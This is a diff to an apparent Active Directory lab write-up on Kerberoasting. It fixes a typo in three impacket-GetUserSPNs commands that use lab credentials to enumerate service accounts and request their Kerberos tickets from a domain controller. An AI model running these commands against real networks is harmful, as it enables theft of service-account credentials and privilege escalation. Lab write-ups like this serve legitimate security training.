@@ -435,7 +435,7 @@ Compromise a service account exposing an SPN to obtain privileged access.
 Command used:
 
 ```bash
-impacket-GetUsersSPNs mini.lab/bob:superman -dc-ip 192.168.10.30
+impacket-GetUserSPNs mini.lab/bob:superman -dc-ip 192.168.10.30
 ```
 
 Result obtained:
@@ -447,7 +447,7 @@ _Figure 3.3 - Enumeration of accounts with SPNs - `impacket-GetUserSPNs`_
 Command used:
 
 ```bash
-impacket-GetUsersSPNs mini.lab/bob:superman -request -dc-ip 192.168.10.30
+impacket-GetUserSPNs mini.lab/bob:superman -request -dc-ip 192.168.10.30
 ```
 
 Result obtained:
@@ -471,7 +471,7 @@ _Figure 3.5 - Synchronization of the attacker’s clock with that of the DC - `n
 Command used:
 
 ```bash
-impacket-GetUsersSPNs mini.lab/bob:superman -request -dc-ip 192.168.10.30
+impacket-GetUserSPNs mini.lab/bob:superman -request -dc-ip 192.168.10.30
 ```
 
 Result obtained:
